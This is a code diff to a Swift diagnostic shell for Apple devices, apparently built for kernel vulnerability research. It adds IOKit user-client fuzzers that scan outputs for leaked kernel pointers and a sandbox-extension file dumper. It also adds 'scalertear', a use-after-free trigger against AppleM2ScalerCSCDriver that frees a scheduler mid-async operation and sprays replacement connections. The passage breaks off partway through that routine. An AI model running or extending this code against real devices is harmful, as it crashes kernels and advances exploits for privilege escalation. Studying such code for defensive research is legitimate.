+        defer {
+            if let releaseSym = dlsym(lib, "sandbox_extension_release") {
+                typealias Release = @convention(c) (Int32) -> Int32
+                _ = unsafeBitCast(releaseSym, to: Release.self)(handle)
+            }
+            dlclose(lib)
+        }
+        let fd = open(path, O_RDONLY)
+        guard fd >= 0 else {
+            return "sbxread: consumed handle=\(handle), open failed errno=\(errno)\n"
+        }
+        defer { close(fd) }
+        let maxBytes = 256 * 1024
+        var data = Data()
+        data.reserveCapacity(maxBytes)
+        var buf = [UInt8](repeating: 0, count: 65536)
+        while data.count < maxBytes {
+            let want = min(buf.count, maxBytes - data.count)
+            let n = read(fd, &buf, want)
+            if n <= 0 { break }
+            data.append(contentsOf: buf[0..<n])
+        }
+        let prefix = data.prefix(64).map { String(format: "%02x", $0) }.joined()
+        if path.hasSuffix("Info.plist"),
+           let object = try? PropertyListSerialization.propertyList(
+               from: data, options: [], format: nil) {
+            return "sbxread: consumed handle=\(handle) path=\(path) bytes=\(data.count) plist=\(object)\n"
+        }
+        var ascii: [String] = []
+        var current = ""
+        for byte in data {
+            if byte >= 0x20 && byte < 0x7f {
+                current.append(Character(UnicodeScalar(byte)))
+            } else if current.count >= 4 {
+                ascii.append(current)
+                current.removeAll(keepingCapacity: true)
+            } else {
+                current.removeAll(keepingCapacity: true)
+            }
+        }
+        if current.count >= 4 { ascii.append(current) }
+        if args.count >= 3, args[2].lowercased() == "base64" {
+            return "sbxread: consumed handle=\(handle) path=\(path) bytes=\(data.count) base64=\(data.base64EncodedString())\n"
+        }
+        let shown = ascii.prefix(80).joined(separator: "|")
+        return "sbxread: consumed handle=\(handle) path=\(path) bytes=\(data.count) prefix=\(prefix) strings=\(shown)\n"
+    }
+
     // MARK: - dyld (loaded image inventory)
     //
     // Decides whether Metal shader compilation happens in THIS process. If a
@@ -3941,6 +4843,10 @@ final class BuiltinShell: ShellLike {
     private func cmdFuzzSvc(args: [String]) -> String {
         // optional "max=<n>" selects the selector ceiling (default 48)
         var rest = args
+        let outputScan = rest.contains("scan")
+        let coverage = rest.contains("coverage")
+        rest.removeAll { $0 == "scan" }
+        rest.removeAll { $0 == "coverage" }
         var maxSel = 48
         var minSel = 0
         if let i = rest.firstIndex(where: { $0.hasPrefix("max=") }) {
@@ -3976,7 +4882,12 @@ final class BuiltinShell: ShellLike {
         ]
 
         var lines = ["fuzzsvc: \(services.count) service(s), \(seconds)s budget, "
-                     + "selectors 0..<\(maxSel), \(shapes.count) shapes"]
+                     + "selectors \(minSel)..<\(maxSel), \(shapes.count) shapes"]
+        if coverage {
+            let shapeText = shapes.map { "\($0.0)/\($0.1)/\($0.2)/\($0.3)" }
+                .joined(separator: ",")
+            lines.append("coverage shape-set(si/st/so/sos)=\(shapeText)")
+        }
         guard let kit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit",
                                RTLD_LAZY) else {
             return "fuzzsvc: dlopen IOKit failed\n"
@@ -4009,22 +4920,30 @@ final class BuiltinShell: ShellLike {
 
         let deadline = Date().addingTimeInterval(seconds)
         var totalCalls = 0
+        var pointerCandidates = 0
 
         for name in services {
+            let serviceCallsStart = totalCalls
             guard let dict = ioMatch(name) else { continue }
             let svc = ioGet(0, dict as UnsafeMutableRawPointer?)
             if svc == 0 { lines.append("  \(name): not present"); continue }
-            // try a few open types; keep the first that succeeds
+            // Try every numerically reachable open type; keep the first that
+            // succeeds.  Some user clients are only reachable at types 4..7,
+            // so stopping at 3 makes fuzzsvc silently miss their selectors.
             var conn: UInt32 = 0
             var usedType: UInt32 = 0
             var opened = false
-            for t: UInt32 in 0...3 {
+            for t: UInt32 in 0...7 {
                 conn = 0
                 if ioOpen(svc, task, t, &conn) == 0 && conn != 0 {
                     usedType = t; opened = true; break
                 }
             }
-            if !opened { lines.append("  \(name): cannot open (t0..t3)"); continue }
+            if !opened {
+                lines.append("  \(name): cannot open (t0..t7)")
+                if coverage { lines.append("  coverage service=\(name) attempted=0 untested=all") }
+                continue
+            }
 
             // The class of the IOUserClient the service actually instantiated.
             // IOServiceOpen hands back a Mach port whose object is the user
@@ -4038,6 +4957,12 @@ final class BuiltinShell: ShellLike {
             let connClass = ckr == 0 ? String(cString: cname) : "?\((ckr))"
 
             var hits: [(Int, Int, Int, Int, Int, UInt32)] = []
+            var coverageCalls = [Int: Int]()
+            var coverageBadArgument = [Int: Int]()
+            var coverageAccepted = [Int: Int]()
+            var coverageCodes = [Int: [UInt32: Int]]()
+            var coverageShapes = [Int: [String]]()
+            var coverageOutputSizes = [Int: [String]]()
             outer: for sel in minSel..<maxSel {
                 for (si, st, soc, sos) in shapes {
                     if Date() > deadline { break outer }
@@ -4056,6 +4981,42 @@ final class BuiltinShell: ShellLike {
                     }
                     totalCalls += 1
                     let code = UInt32(bitPattern: kr)
+                    if coverage {
+                        let shape = "\(si)/\(st)/\(soc)/\(sos)"
+                        coverageCalls[sel, default: 0] += 1
+                        coverageCodes[sel, default: [:]][code, default: 0] += 1
+                        if code == 0xe00002c2 {
+                            coverageBadArgument[sel, default: 0] += 1
+                        } else {
+                            coverageAccepted[sel, default: 0] += 1
+                            coverageShapes[sel, default: []].append(shape)
+                            coverageOutputSizes[sel, default: []].append("\(soCnt)/\(stoCnt)")
+                        }
+                    }
+                    if outputScan {
+                        let isKPTR: (UInt64) -> Bool = { value in
+                            (value & 0xffff000000000000) == 0xffff000000000000
+                                && value != 0xffffffffffffffff
+                        }
+                        let scalarHits = out.prefix(Int(soCnt)).enumerated().compactMap { isKPTR($0.element) ? $0.offset : nil }
+                        let byteCount = min(max(stoCnt, 0), sOut.count)
+                        var structHits: [Int] = []
+                        if byteCount >= 8 {
+                            for off in stride(from: 0, through: byteCount - 8, by: 8) {
+                                let value = sOut[off..<off + 8].enumerated().reduce(UInt64(0)) {
+                                    $0 | (UInt64($1.element) << (UInt64($1.offset) * 8))
+                                }
+                                if isKPTR(value) { structHits.append(off) }
+                            }
+                        }
+                        if !scalarHits.isEmpty || !structHits.isEmpty {
+                            pointerCandidates += scalarHits.count + structHits.count
+                            lines.append(String(format: "  KPTR candidate %@ sel=%d si=%d st=%d so=%d stosz=%d scalar=%@ structOffsets=%@",
+                                                name, sel, si, st, soc, sos,
+                                                scalarHits.map(String.init).joined(separator: ","),
+                                                structHits.map(String.init).joined(separator: ",")))
+                        }
+                    }
                     if code != 0xe00002c2 {
                         hits.append((sel, si, st, soc, sos, code))
                     }
@@ -4063,6 +5024,28 @@ final class BuiltinShell: ShellLike {
             }
             _ = ioClose(conn)
             lines.append("  \(name): type \(usedType) client=\(connClass), \(hits.count) non-BadArgument")
+            if coverage {
+                let attempted = totalCalls - serviceCallsStart
+                let coverageState = attempted == (maxSel - minSel) * shapes.count ? "none" : "partial"
+                lines.append("  coverage service=\(name) type=\(usedType) selectors=\(maxSel - minSel) "
+                             + "shapes=\(shapes.count) attempted=\(attempted) "
+                             + "untested=\(coverageState)")
+                for sel in minSel..<maxSel {
+                    let calls = coverageCalls[sel, default: 0]
+                    let bad = coverageBadArgument[sel, default: 0]
+                    let accepted = coverageAccepted[sel, default: 0]
+                    let shapeList = coverageShapes[sel, default: []]
+                    let codes = coverageCodes[sel, default: [:]].sorted { $0.key < $1.key }
+                        .map { String(format: "0x%08x:%d", $0.key, $0.value) }
+                        .joined(separator: ",")
+                    let sizes = Dictionary(grouping: coverageOutputSizes[sel, default: []], by: { $0 })
+                        .mapValues { $0.count }.sorted { $0.key < $1.key }
+                        .map { "\($0.key):\($0.value)" }.joined(separator: ",")
+                    lines.append("  coverage sel=\(sel) calls=\(calls) badarg=\(bad) accepted=\(accepted) "
+                                 + "acceptedShapes=\(shapeList.joined(separator: ";")) "
+                                 + "codes=\(codes) outputSizes(so/sto)=\(sizes)")
+                }
+            }
             // compact, complete per-selector summary: no truncation
             var bySel: [Int: [(Int, Int, Int, Int, UInt32)]] = [:]
             for (sel, si, st, soc, sos, code) in hits {
@@ -4083,7 +5066,22 @@ final class BuiltinShell: ShellLike {
             }
         }
         lines.append("  total calls: \(totalCalls)")
+        if outputScan {
+            lines.append("  output-pointer candidates=\(pointerCandidates)")
+            lines.append("  verdict: candidate-only; no dereference, address validation, or write")
+        }
+        if coverage {
+            lines.append("  coverage total attempted=\(totalCalls) expected=\(services.count * (maxSel - minSel) * shapes.count)")
+        }
         return lines.joined(separator: "\n") + "\n"
+    }
+
+    private func cmdFuzzScan(args: [String]) -> String {
+        return cmdFuzzSvc(args: ["scan"] + args)
+    }
+
+    private func cmdFuzzCoverage(args: [String]) -> String {
+        return cmdFuzzSvc(args: ["coverage"] + args)
     }
 
     // MARK: - selsweep (exact-declared-shape IOKit selector sweep)
@@ -4121,7 +5119,7 @@ final class BuiltinShell: ShellLike {
     // iteration for crash bisection, and reports drift.
     //
     //   cfuzz svc=NAME [sel=N] [si=N] st=HEX [so=N] [sto=HEX] [type=T] [async]
-    //         [iters=N] [seed=HEX] [set=off:val:width,..]
+    //         [iters=N] [seed=HEX] [s0=HEX] [set=off:val:width,..]
     private func cmdContentFuzz(args: [String]) -> String {
         var service = "AppleJPEGDriver"
         var sel: UInt32 = 1
@@ -4131,6 +5129,7 @@ final class BuiltinShell: ShellLike {
         var sos = 88
         var iters = 200
         var seed: UInt64 = 0x1234_5678_9abc_def0
+        var fixedScalar0: UInt64? = nil
         var useAsync = false
         var openType: UInt32 = 0
         var fixed: [(Int, UInt64, Int)] = []
@@ -4147,6 +5146,7 @@ final class BuiltinShell: ShellLike {
                 case "type": openType = UInt32(v) ?? openType
                 case "iters": iters = max(1, min(20000, Int(v) ?? iters))
                 case "seed": seed = UInt64(v, radix: 16) ?? seed
+                case "s0": fixedScalar0 = UInt64(v, radix: 16)
                 case "set":
                     for item in v.split(separator: ",") {
                         let p = item.split(separator: ":")
@@ -4251,6 +5251,7 @@ final class BuiltinShell: ShellLike {
 
         func fillRandom() {
             for i in 0..<input.count { input[i] = rnd() }
+            if let s0 = fixedScalar0, !input.isEmpty { input[0] = s0 }
             for i in 0..<sIn.count { sIn[i] = UInt8(truncatingIfNeeded: rnd() >> 7) }
             for (off, val, wdt) in fixed {
                 var v = val
@@ -4267,8 +5268,9 @@ final class BuiltinShell: ShellLike {
         let base = callOnce()
 
         var drift = 0
-        var lines = [String(format: "cfuzz: %@ sel %u %@ si=%d st=%#x so=%d sto=%#x iters=%d seed=%#llx",
-                            service, sel, useAsync ? "async" : "sync", sic, st, soc, sos, iters, seed),
+        var lines = [String(format: "cfuzz: %@ sel %u %@ si=%d st=%#x so=%d sto=%#x iters=%d seed=%#llx%@",
+                            service, sel, useAsync ? "async" : "sync", sic, st, soc, sos, iters, seed,
+                            fixedScalar0.map { String(format: " s0=%#llx", $0) } ?? ""),
                      String(format: "  baseline(zeroed) -> 0x%08x  journal %@", base, journal)]
         for it in 0..<iters {
             fillRandom()
@@ -4291,6 +5293,7 @@ final class BuiltinShell: ShellLike {
         var svcList: [String]? = nil
         var skip = Set<String>()
         var onlySel: Int? = nil
+        var onlyType: UInt32? = nil
         var npat = 4
         var budget = 30.0
         for a in args {
@@ -4301,6 +5304,7 @@ final class BuiltinShell: ShellLike {
             }
             else if a.hasPrefix("skip=") { skip = Set(String(a.dropFirst(5)).split(separator: ",").map(String.init)) }
             else if a.hasPrefix("sel=") { onlySel = Int(a.dropFirst(4)) }
+            else if a.hasPrefix("type=") { onlyType = UInt32(a.dropFirst(5)) }
             else if a.hasPrefix("pats=") { npat = max(1, min(4, Int(a.dropFirst(5)) ?? 4)) }
             else if a.hasPrefix("secs=") { budget = Double(a.dropFirst(5)) ?? 30 }
         }
@@ -4341,6 +5345,8 @@ final class BuiltinShell: ShellLike {
         jh?.seekToEndOfFile()
         func note(_ line: String) {
             jh?.write(Data("\(Date()): \(line)\n".utf8))
+            // Fsync so a kernel panic mid-sweep cannot lose the last PRE line.
+            jh?.synchronizeFile()
         }
 
         // Structure-size ladder for kIOUCVariableStructureSize. Small sizes
@@ -4380,11 +5386,20 @@ final class BuiltinShell: ShellLike {
             var conn: UInt32 = 0
             var usedType: UInt32 = 0
             var opened = false
-            for t: UInt32 in 0...3 {
+            // Open-type range: honour an explicit `type=`, else sweep 0..7.
+            // This used to be fixed at 0...3, so a client that only opens at
+            // type 4..7 (svcscan shows AppleCLCD2/AppleJPEGDriver/AppleKeyStore/
+            // AppleM2ScalerCSCDriver reachable at types 0..7, and
+            // H1xANELoadBalancer at 1 and 4) was reported "cannot open (t0..t3)".
+            let typeRange: [UInt32] = onlyType.map { [$0] } ?? Array(0...7)
+            for t: UInt32 in typeRange {
                 conn = 0
                 if ioOpen(svc, task, t, &conn) == 0 && conn != 0 { usedType = t; opened = true; break }
             }
-            if !opened { lines.append("  \(name): cannot open (t0..t3)"); continue }
+            if !opened {
+                lines.append("  \(name): cannot open (t\(typeRange.first!)..t\(typeRange.last!))")
+                continue
+            }
             var cname = [CChar](repeating: 0, count: 128)
             let ckr = cname.withUnsafeMutableBufferPointer { ioGetClass(conn, $0.baseAddress) }
             let connClass = ckr == 0 ? String(cString: cname) : "?\(ckr)"
@@ -4471,6 +5486,33 @@ final class BuiltinShell: ShellLike {
                             if reached[skey] == nil { reached[skey] = [UInt32?](repeating: nil, count: npat) }
                             reached[skey]![pat] = code
                         }
+                        // scan struct-out and scalar-out for kernel-range values
+                        let KRANGE_SS: UInt64 = 0xfffffff000000000
+                        let KTEXT_SS:  UInt64 = 0xfffffff040000000
+                        func clsSS(_ v: UInt64) -> String? {
+                            guard v >= KRANGE_SS else { return nil }
+                            return v < KTEXT_SS ? "kernel-text?" : "kernel-data/other?"
+                        }
+                        // scalar outputs
+                        for (oi, ov) in out.prefix(Int(soCnt)).enumerated() {
+                            if let c = clsSS(ov) {
+                                note("KPTR sel=\(sh.sel) so[\(oi)]=\(String(format:"%#018llx",ov)) [\(c)] kr=\(String(format:"%#x",code))")
+                                lines.append(String(format:"    KPTR sel=%d so[%d]=%#018llx [%@] kr=%#x pat=%d",
+                                                    sh.sel, oi, ov, c, code, pat))
+                            }
+                        }
+                        // struct output
+                        sOut.withUnsafeBytes { p in
+                            let ptr = p.baseAddress!.assumingMemoryBound(to: UInt64.self)
+                            for i in 0..<(stoCnt/8) {
+                                let v = ptr[i]
+                                if let c = clsSS(v) {
+                                    note("KPTR sel=\(sh.sel) sOut[+\(i*8)]=\(String(format:"%#018llx",v)) [\(c)] kr=\(String(format:"%#x",code))")
+                                    lines.append(String(format:"    KPTR sel=%d sOut[+%d]=%#018llx [%@] kr=%#x pat=%d",
+                                                        sh.sel, i*8, v, c, code, pat))
+                                }
+                            }
+                        }
                     }
                 }
             }
@@ -4535,6 +5577,360 @@ final class BuiltinShell: ShellLike {
         ]
         return ioExactMethodProbe(service: "AppleM2ScalerCSCDriver", label: "scalerfuzz",
                                   probes: probes)
+    }
+
+    /// Exercise the non-null IOSurfaceAccelerator property path used by the
+    /// scaler client parser. This is a bounded diagnostic: it uses ordinary
+    /// 64x64 BGRA surfaces, records the return code and destination canary,
+    /// and never supplies kernel addresses or attempts privilege changes.
+    private func cmdScalerProps(args: [String]) -> String {
+        let stage = args.first?.lowercased()
+        var out = ["scalerprops — bounded non-null IOSurfaceAccelerator properties uid=\(getuid())"]
+        let fwPath = "/System/Library/PrivateFrameworks/IOSurfaceAccelerator.framework/IOSurfaceAccelerator"
+        guard let fw = dlopen(fwPath, RTLD_LAZY) else {
+            return out.joined(separator: "\n") + "\n  dlopen failed\n"
+        }
+        defer { dlclose(fw) }
+        guard let pCreate = dlsym(fw, "IOSurfaceAcceleratorCreate"),
+              let pTransfer = dlsym(fw, "IOSurfaceAcceleratorTransferSurface") else {
+            return out.joined(separator: "\n") + "\n  required symbols unavailable\n"
+        }
+        typealias CreateFn = @convention(c) (
+            OpaquePointer?, UInt32, UnsafeMutablePointer<OpaquePointer?>?
+        ) -> Int32
+        typealias TransferFn = @convention(c) (
+            OpaquePointer, OpaquePointer, OpaquePointer, CFDictionary?,
+            UnsafeMutablePointer<OpaquePointer?>?
+        ) -> Int32
+        let create = unsafeBitCast(pCreate, to: CreateFn.self)
+        let transfer = unsafeBitCast(pTransfer, to: TransferFn.self)
+        var rawAccel: OpaquePointer? = nil
+        let createKR = create(nil, 0, &rawAccel)
+        out.append(String(format: "  create kr=0x%08x", UInt32(bitPattern: createKR)))
+        guard createKR == 0, let accel = rawAccel else { return out.joined(separator: "\n") + "\n" }
+        if stage == "create" { return out.joined(separator: "\n") + "\n" }
+
+        // Use the same raw IOSurface entry points as the existing scaler
+        // control path below. The Swift IOSurfaceRef wrappers can trap when
+        // a private-framework call is made from the sandboxed helper.
+        guard let sfw = dlopen("/System/Library/Frameworks/IOSurface.framework/IOSurface", RTLD_LAZY),
+              let pSurfaceCreate = dlsym(sfw, "IOSurfaceCreate"),
+              let pSurfaceLock = dlsym(sfw, "IOSurfaceLock"),
+              let pSurfaceUnlock = dlsym(sfw, "IOSurfaceUnlock"),
+              let pSurfaceBase = dlsym(sfw, "IOSurfaceGetBaseAddress") else {
+            return out.joined(separator: "\n") + "\n  IOSurface symbols unavailable\n"
+        }
+        defer { dlclose(sfw) }
+        typealias SurfaceCreateFn = @convention(c) (CFDictionary) -> Unmanaged<CFTypeRef>?
+        typealias SurfaceLockFn = @convention(c) (UnsafeMutableRawPointer?, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32
+        typealias SurfaceBaseFn = @convention(c) (UnsafeMutableRawPointer?) -> UnsafeMutableRawPointer?
+        let surfaceCreate = unsafeBitCast(pSurfaceCreate, to: SurfaceCreateFn.self)
+        let surfaceLock = unsafeBitCast(pSurfaceLock, to: SurfaceLockFn.self)
+        let surfaceUnlock = unsafeBitCast(pSurfaceUnlock, to: SurfaceLockFn.self)
+        let surfaceBase = unsafeBitCast(pSurfaceBase, to: SurfaceBaseFn.self)
+        var keptSurfaces: [CFTypeRef] = []
+
+        func makeSurface(_ fill: UInt8) -> UnsafeMutableRawPointer? {
+            let props: [String: Any] = [
+                "IOSurfaceWidth": 64, "IOSurfaceHeight": 64,
+                "IOSurfaceBytesPerElement": 4,
+                "IOSurfacePixelFormat": 1111970369,
+                "IOSurfaceAllocSize": 0x4000,
+            ]
+            guard let ref = surfaceCreate(props as CFDictionary)?.takeRetainedValue() else { return nil }
+            keptSurfaces.append(ref)
+            let ptr = Unmanaged.passUnretained(ref).toOpaque()
+            var seed: UInt32 = 0
+            _ = surfaceLock(ptr, 0, &seed)
+            if let base = surfaceBase(ptr) { memset(base, Int32(fill), 0x4000) }
+            _ = surfaceUnlock(ptr, 0, &seed)
+            return ptr
+        }
+
+        func u32(_ value: UInt32, _ bytes: inout [UInt8], _ offset: Int) {
+            bytes[offset] = UInt8(truncatingIfNeeded: value)
+            bytes[offset + 1] = UInt8(truncatingIfNeeded: value >> 8)
+            bytes[offset + 2] = UInt8(truncatingIfNeeded: value >> 16)
+            bytes[offset + 3] = UInt8(truncatingIfNeeded: value >> 24)
+        }
+
+        func commItem(_ first: UInt32, _ firstAux: UInt32,
+                      _ second: UInt32, _ secondAux: UInt32) -> Data {
+            var bytes = [UInt8](repeating: 0, count: 0x28)
+            u32(first, &bytes, 0)
+            u32(firstAux, &bytes, 0x10)
+            u32(second, &bytes, 0x14)
+            u32(secondAux, &bytes, 0x20)
+            return Data(bytes)
+        }
+
+        let bins8 = (0..<8).map { NSNumber(value: $0) }
+        let bins9 = (0..<9).map { NSNumber(value: $0) }
+        let cases: [(String, [String: Any]?)] = [
+            ("nil-properties", nil),
+            ("dither-0", ["DitherControl": NSNumber(value: 0)]),
+            ("dither-3", ["DitherControl": NSNumber(value: 3)]),
+            ("dither-4", ["DitherControl": NSNumber(value: 4)]),
+            ("hist-bins-8", [
+                "HistogramBinMode": NSNumber(value: 2),
+                "HistogramPixelBins": bins8,
+            ]),
+            ("hist-bins-9", [
+                "HistogramBinMode": NSNumber(value: 2),
+                "HistogramPixelBins": bins9,
+            ]),
+            ("comm-type3-zero", [
+                "IOSurfaceAcceleratorCommApi": [commItem(3, 0, 0, 0)],
+            ]),
+            ("comm-type3-max", [
+                "IOSurfaceAcceleratorCommApi": [commItem(3, UInt32.max, 3, UInt32.max)],
+            ]),
+            ("comm-five-entries", [
+                "IOSurfaceAcceleratorCommApi": [
+                    commItem(0, 0, 0, 0), commItem(1, 0, 1, 0),
+                    commItem(2, 0, 2, 0), commItem(3, 0x1008, 3, 0x1008),
+                    commItem(4, 0x9008, 3, 0x1008),
+                ],
+            ]),
+        ]
+
+        for (name, propertyMap) in cases {
+            if let stage, stage.hasPrefix("case:"), stage != "case:\(name)" { continue }
+            guard let srcPtr = makeSurface(0x41), let dstPtr = makeSurface(0xcc) else {
+                out.append("  \(name): surface allocation failed")
+                continue
+            }
+            if stage == "surface" {
+                out.append("  surface setup ok")
+                return out.joined(separator: "\n") + "\n"
+            }
+            var propertyRef: CFDictionary? = nil
+            var keptDictionary: NSDictionary? = nil
+            if let propertyMap {
+                // Keep a concrete ObjC dictionary alive for the duration of
+                // the SPI call; passing a Swift-native bridged dictionary
+                // directly can fault inside the private parser.
+                let objcDictionary = NSDictionary(dictionary: propertyMap)
+                keptDictionary = objcDictionary
+                propertyRef = objcDictionary as CFDictionary
+            }
+            let kr = transfer(accel, OpaquePointer(srcPtr), OpaquePointer(dstPtr), propertyRef, nil)
+            _ = keptDictionary
+            if stage == "transfer" {
+                out.append(String(format: "  first transfer kr=0x%08x", UInt32(bitPattern: kr)))
+                return out.joined(separator: "\n") + "\n"
+            }
+            var seed: UInt32 = 0
+            _ = surfaceLock(dstPtr, 0, &seed)
+            guard let rawBase = surfaceBase(dstPtr) else {
+                _ = surfaceUnlock(dstPtr, 0, &seed)
+                out.append("  \(name) surface base unavailable")
+                continue
+            }
+            let base = rawBase.assumingMemoryBound(to: UInt8.self)
+            var sourceByteCount = 0
+            var canaryCount = 0
+            for i in 0..<0x4000 {
+                if base[i] == 0x41 { sourceByteCount += 1 }
+                if base[i] == 0xcc { canaryCount += 1 }
+            }
+            _ = surfaceUnlock(dstPtr, 0, &seed)
+            let paddedName = name.padding(toLength: 18, withPad: " ", startingAt: 0)
+            out.append("  \(paddedName) kr=0x\(String(format: "%08x", UInt32(bitPattern: kr))) src-bytes=\(sourceByteCount) dst-canary=\(canaryCount)/16384")
+        }
+        out.append("  oracle: return codes and canary changes only; no kernel-memory claim")
+        return out.joined(separator: "\n") + "\n"
+    }
+
+    /// scalertear — AppleM2Scaler scheduler UAF crash-only test.
+    /// Opens a client, queues sel-10 (state setup) + sel-1 async (scheduler op),
+    /// then closes immediately. If the pending async op accesses the freed
+    /// scheduler object before returning, the kernel panics — confirming the UAF.
+    /// Oracle: kernel panic at 0xfffffff008d0XXXX (AppleM2ScalerCSCDriver).
+    /// Survived run = async path completed synchronously OR timing not hit.
+    private func cmdScalerTear(args: [String]) -> String {
+        var out = ["scalertear — AppleM2Scaler scheduler UAF (crash-only test)"]
+        let iters = args.first.flatMap { Int($0) } ?? 1
+        let markerProbe = args.contains("markerprobe")
+        out.append("  iters=\(iters)")
+        if markerProbe {
+            out.append("  mode=marker-only (no async submissions)")
+        }
+
+        guard let kit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY) else {
+            return "scalertear: dlopen IOKit failed\n"
+        }
+        defer { dlclose(kit) }
+        guard let fMatch = dlsym(kit, "IOServiceMatching"),
+              let fGet   = dlsym(kit, "IOServiceGetMatchingService"),
+              let fOpen  = dlsym(kit, "IOServiceOpen"),
+              let fClose = dlsym(kit, "IOServiceClose"),
+              let fRel   = dlsym(kit, "IOObjectRelease"),
+              let fTask  = dlsym(kit, "mach_task_self_"),
+              let fCM    = dlsym(kit, "IOConnectCallMethod") else {
+            return "scalertear: IOKit symbols missing\n"
+        }
+        let ioMatch  = unsafeBitCast(fMatch, to: (@convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?).self)
+        let ioGet    = unsafeBitCast(fGet,   to: (@convention(c) (UInt32, UnsafeMutableRawPointer?) -> UInt32).self)
+        let ioOpen   = unsafeBitCast(fOpen,  to: (@convention(c) (UInt32, UInt32, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32).self)
+        let ioClose  = unsafeBitCast(fClose, to: (@convention(c) (UInt32) -> Int32).self)
+        let ioRel    = unsafeBitCast(fRel,   to: (@convention(c) (UInt32) -> Int32).self)
+        let task     = fTask.assumingMemoryBound(to: UInt32.self).pointee
+        typealias CMFn = @convention(c) (UInt32, UInt32, UnsafePointer<UInt64>?, UInt32,
+                                         UnsafeRawPointer?, Int, UnsafeMutablePointer<UInt64>?,
+                                         UnsafeMutablePointer<UInt32>?, UnsafeMutableRawPointer?,
+                                         UnsafeMutablePointer<Int>?) -> Int32
+        let callM = unsafeBitCast(fCM, to: CMFn.self)
+
+        guard let dict = ioMatch("AppleM2ScalerCSCDriver") else {
+            return "scalertear: IOServiceMatching failed\n"
+        }
+        let svc = ioGet(0, dict)
+        guard svc != 0 else {
+            return "scalertear: AppleM2ScalerCSCDriver not found\n"
+        }
+        defer { _ = ioRel(svc) }
+
+        let surfaceProps: [AnyHashable: Any] = [
+            kIOSurfaceWidth: 32,
+            kIOSurfaceHeight: 32,
+            kIOSurfaceBytesPerElement: 4,
+            kIOSurfacePixelFormat: 0x42475241
+        ]
+        guard let srcSurface = IOSurfaceCreate(surfaceProps as CFDictionary),
+              let dstSurface = IOSurfaceCreate(surfaceProps as CFDictionary) else {
+            return "scalertear: IOSurfaceCreate failed\n"
+        }
+        let srcID = IOSurfaceGetID(srcSurface)
+        let dstID = IOSurfaceGetID(dstSurface)
+        var baseline = [UInt8](repeating: 0, count: 0x1b0)
+        withUnsafeBytes(of: srcID) { baseline.replaceSubrange(0..<4, with: $0) }
+        withUnsafeBytes(of: dstID) { baseline.replaceSubrange(4..<8, with: $0) }
+
+        func callMethod(_ conn: UInt32, selector: UInt32,
+                        scalars: [UInt64], structure: inout [UInt8]) -> Int32 {
+            var scalarOut = [UInt64](repeating: 0, count: 1)
+            var scalarOutCount: UInt32 = 0
+            var structOutCount = 0
+            return scalars.withUnsafeBufferPointer { scalarBuf in
+                structure.withUnsafeBytes { structBuf in
+                    callM(conn, selector, scalarBuf.baseAddress,
+                          UInt32(scalars.count), structBuf.baseAddress,
+                          structure.count, &scalarOut, &scalarOutCount,
+                          nil, &structOutCount)
+                }
+            }
+        }
+
+        for iteration in 1...max(1, iters) {
+            out.append("  --- iter \(iteration) ---")
+            var conn: UInt32 = 0
+            let openKr = ioOpen(svc, task, 0, &conn)
+            guard openKr == 0, conn != 0 else {
+                out.append(String(format: "  open kr=0x%08x — aborting", UInt32(bitPattern: openKr)))
+                break
+            }
+            out.append(String(format: "  open: kr=0 conn=0x%x", conn))
+
+            // Establish the ordinary synchronous path before creating
+            // scheduler-owned async entries.
+            var syncS1 = baseline
+            var syncFlag: UInt64 = 0
+            withUnsafeBytes(of: &syncFlag) { syncS1.replaceSubrange(8..<16, with: $0) }
+            let krSync = callMethod(conn, selector: 1, scalars: [], structure: &syncS1)
+            out.append(String(format: "  sel-1 sync: kr=0x%08x", UInt32(bitPattern: krSync)))
+
+            if markerProbe {
+                // The public 26.4 PoC relies on arbitrary 32-bit selector-10
+                // markers.  24A446 was previously assumed to accept only
+                // small state values, so test the exact public markers before
+                // attempting any teardown sequence.
+                var dead = [UInt8](repeating: 0, count: 0x18)
+                var deadMarker: UInt32 = 0xDEAD0001
+                withUnsafeBytes(of: &deadMarker) { dead.replaceSubrange(0..<4, with: $0) }
+                let krDead = callMethod(conn, selector: 10, scalars: [0, 0, 0], structure: &dead)
+                out.append(String(format: "  public victim marker 0xDEAD0001: kr=0x%08x", UInt32(bitPattern: krDead)))
+                _ = ioClose(conn)
+
+                var replacement: UInt32 = 0
+                let openReplacement = ioOpen(svc, task, 0, &replacement)
+                guard openReplacement == 0, replacement != 0 else {
+                    out.append(String(format: "  replacement open: kr=0x%08x", UInt32(bitPattern: openReplacement)))
+                    continue
+                }
+                var beef = [UInt8](repeating: 0, count: 0x18)
+                var beefMarker: UInt32 = 0xBEEF0002
+                withUnsafeBytes(of: &beefMarker) { beef.replaceSubrange(0..<4, with: $0) }
+                let krBeef = callMethod(replacement, selector: 10, scalars: [0, 0, 0], structure: &beef)
+                out.append(String(format: "  public spray marker 0xBEEF0002: kr=0x%08x", UInt32(bitPattern: krBeef)))
+                _ = ioClose(replacement)
+                continue
+            }
+
+            // sel-10: three scalar inputs plus a 0x18-byte structure. The
+            // 24A446 handler accepts only state values 0...3 in the first
+            // word; the public DEAD/BEEF markers are rejected on this build.
+            // Keep two valid states so replacement reuse remains observable.
+            var s10 = [UInt8](repeating: 0, count: 0x18)
+            var victimMarker: UInt32 = 0
+            withUnsafeBytes(of: &victimMarker) { s10.replaceSubrange(0..<4, with: $0) }
+            let kr10 = callMethod(conn, selector: 10, scalars: [0, 0, 0], structure: &s10)
+            out.append(String(format: "  sel-10: kr=0x%08x state=0", UInt32(bitPattern: kr10)))
+
+            // sel-1: the public ABI uses the same 0x1b0 structure, with the
+            // async flag at +0x8 and the IOSurface IDs at +0/+0x4.
+            var asyncFlag: UInt64 = 1
+            var victimSubmitted = 0
+            for _ in 0..<50 {
+                var s1 = baseline
+                withUnsafeBytes(of: &asyncFlag) { s1.replaceSubrange(8..<16, with: $0) }
+                let kr1 = callMethod(conn, selector: 1, scalars: [], structure: &s1)
+                if kr1 == 0 { victimSubmitted += 1 }
+            }
+            out.append("  sel-1 async: \(victimSubmitted)/50 submitted")
+
+            // CLOSE IMMEDIATELY — frees scheduler while op may still hold stale ptr
+            _ = ioClose(conn)
+            out.append("  close: done — scheduler freed")
+
+            // Replacement connections, not generic Foundation allocations,
+            // are the relevant spray: selector 10 places state=1 in the
+            // same per-client field that the stale scheduler entry reads.
